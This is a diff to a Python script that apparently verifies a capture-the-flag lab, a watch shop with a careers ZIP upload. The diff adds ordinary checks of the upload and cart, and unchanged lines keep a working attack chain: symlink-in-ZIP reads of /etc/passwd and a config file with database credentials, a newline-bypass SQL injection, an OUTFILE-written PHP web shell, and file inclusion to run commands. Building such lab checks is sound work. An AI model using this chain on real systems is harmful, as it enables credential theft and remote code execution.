@@ -55,20 +55,31 @@ def leak(target):
     return contents
 
 
-print("[1/12] Recon public watch shop and careers upload")
+print("[1/13] Recon public watch shop and careers upload")
 _, home = get("/")
 assert "ZIPPING" in home and "/shop/" in home
 _, form = get("/upload.php")
 assert 'name="zip_file"' in form and "ZIP archive" in form
 
-print("[2/12] Confirm normal product records and PDF-only ZIP validation")
+print("[2/13] Normal careers upload accepts one PDF inside a ZIP")
 _, item = get("/shop/index.php?page=product&id=1")
 assert "Classic Leather" in item
+valid = io.BytesIO()
+with zipfile.ZipFile(valid, "w") as archive:
+    archive.writestr("resume.pdf", b"%PDF-1.4" + bytes([10]) + b"% Normal resume submission" + bytes([10]) + b"%%EOF" + bytes([10]))
+_, uploaded = upload_zip("resume.zip", valid.getvalue())
+assert "Your CV was uploaded successfully." in uploaded
+resume_link = re.search(r'href="(/uploads/[a-f0-9]{32}/resume[.]pdf)"', uploaded)
+assert resume_link, uploaded[-1000:]
+_, stored_resume = get(resume_link.group(1))
+assert "%PDF-1.4" in stored_resume and "Normal resume submission" in stored_resume
+
 invalid = io.BytesIO()
 with zipfile.ZipFile(invalid, "w") as archive:
     archive.writestr("plain.txt", "not a PDF")
 _, rejected = upload_zip("resume.zip", invalid.getvalue())
 assert "must have a .pdf extension" in rejected
+print("PASS: normal careers upload publishes the submitted PDF and rejects non-PDF archives")
 
 
 # Exercise the actual normal ecommerce workflow independently of exploit routes.
@@ -82,12 +93,19 @@ def shop(path, fields=None):
     with shopper.open(urllib.request.Request(BASE + path, data=data, headers=headers), timeout=15) as res:
         return res.status, res.geturl(), res.read().decode("utf-8", "replace")
 
+print("[3/13] Cart quantity update, removal and order checkout")
 _, _, cart_empty = shop("/cart.php")
 assert "Your cart is empty" in cart_empty
 _, _, cart_added = shop("/cart.php", {"action": "add", "product_id": "1", "quantity": "2"})
 assert "Classic Leather" in cart_added and "$378.00" in cart_added
 _, _, cart_again = shop("/cart.php")
 assert "$378.00" in cart_again, "Session cart did not persist"
+_, _, cart_updated = shop("/cart.php", {"action": "update", "product_id": "1", "quantity": "3"})
+assert "$567.00" in cart_updated, "Cart quantity update did not recalculate the subtotal"
+_, _, cart_removed = shop("/cart.php", {"action": "remove", "product_id": "1"})
+assert "Your cart is empty" in cart_removed, "Cart removal did not remove the product"
+_, _, cart_added = shop("/cart.php", {"action": "add", "product_id": "1", "quantity": "2"})
+assert "$378.00" in cart_added
 _, _, checkout_form = shop("/checkout.php")
 assert "Request your order" in checkout_form and 'name="email"' in checkout_form
 _, receipt_url, receipt_page = shop("/checkout.php", {
@@ -101,24 +119,24 @@ _, _, saved_receipt = shop(receipt_path.path + "?" + receipt_path.query)
 assert "Order received" in saved_receipt and "$378.00" in saved_receipt
 _, _, empty_again = shop("/cart.php")
 assert "Your cart is empty" in empty_again, "Checkout did not clear session cart"
-print("PASS: real cart session, price calculation, MariaDB order and receipt lookup")
+print("PASS: real cart add/update/remove, price calculation, MariaDB order and receipt lookup")
 
-print("[3/12] Use a real Unix symlink in a ZIP archive")
+print("[4/13] Use a real Unix symlink in a ZIP archive")
 passwd = leak("/etc/passwd")
 assert "root:x:0:0:" in passwd
 
-print("[4/12] Archive Exposure: read the real application configuration")
+print("[5/13] Archive Exposure: read the real application configuration")
 config = leak("/var/www/html/shop/config.php")
 assert FLAGS["flag01"] in config
 assert "SHOP_DB_HOST" in config and "SHOP_DB_PASSWORD" in config
 print("PASS: Archive Exposure Flag retrieved from the actual PHP configuration")
 
-print("[5/12] Read the real vulnerable product query source")
+print("[6/13] Read the real vulnerable product query source")
 source = leak("/var/www/html/shop/product.php")
 assert "preg_match(" in source and "SELECT * FROM products WHERE id" in source
 assert "PDO::FETCH_ASSOC" in source
 
-print("[6/12] Confirm the input filter rejects obvious SQL syntax")
+print("[7/13] Confirm the input filter rejects obvious SQL syntax")
 try:
     _, ordinary = get("/shop/index.php?" + urllib.parse.urlencode({
         "page": "product", "id": "100' UNION SELECT 1,2,3,4,5,6,7,8-- -1"
@@ -127,7 +145,7 @@ except urllib.error.HTTPError as error:
     ordinary = error.read().decode()
 assert "TIME IS EVERYTHING." in ordinary and "COLLECTION / WATCHES" not in ordinary
 
-print("[7/12] Broken Query: use the newline bypass to query a hidden MariaDB record")
+print("[8/13] Broken Query: use the newline bypass to query a hidden MariaDB record")
 expression = "(SELECT note FROM internal_notes WHERE id=1)"
 injection = "\n100' UNION SELECT 1," + expression + ",3,4,5,6,7,8-- -1"
 _, union = get("/shop/index.php?" + urllib.parse.urlencode({
@@ -136,7 +154,7 @@ _, union = get("/shop/index.php?" + urllib.parse.urlencode({
 assert FLAGS["flag02"] in union
 print("PASS: Broken Query Flag retrieved from the real internal_notes table")
 
-print("[8/12] Confirm the database FILE privilege with a real OUTFILE write")
+print("[9/13] Confirm the database FILE privilege with a real OUTFILE write")
 uid = uuid.uuid4().hex[:10]
 path = "/dev/shm/zipping-" + uid + ".php"
 php = '<?php if(isset($_GET["cmd"])) system($_GET["cmd"]); ?>'
@@ -147,17 +165,17 @@ _, response = get("/shop/index.php?" + urllib.parse.urlencode({
 }))
 assert "Product does not exist!" in response or "Collection" in response
 
-print("[9/12] File to Execution: include the database-created PHP file through the real LFI")
+print("[10/13] File to Execution: include the database-created PHP file through the real LFI")
 url = "/shop/index.php?" + urllib.parse.urlencode({"page": path[:-4], "cmd": "id"})
 _, command_output = get(url)
 assert "uid=33(www-data)" in command_output, command_output[-700:]
 
-print("[10/12] Verify execution is the ordinary Web service account")
+print("[11/13] Verify execution is the ordinary Web service account")
 url = "/shop/index.php?" + urllib.parse.urlencode({"page": path[:-4], "cmd": "whoami"})
 _, whoami = get(url)
 assert "www-data" in whoami
 
-print("[11/12] Retrieve the final execution-stage Flag")
+print("[12/13] Retrieve the final execution-stage Flag")
 url = "/shop/index.php?" + urllib.parse.urlencode({
     "page": path[:-4], "cmd": "cat /home/rektsu/user.txt"
 })
@@ -165,5 +183,5 @@ _, final = get(url)
 assert FLAGS["flag03"] in final
 print("PASS: File to Execution Flag retrieved through PHP LFI as www-data")
 
-print("[12/12] All three Challenge Flags were retrieved through their intended real attack paths")
+print("[13/13] All three Challenge Flags were retrieved through their intended real attack paths")
 print("PASS: Archive Exposure -> Broken Query -> File to Execution")
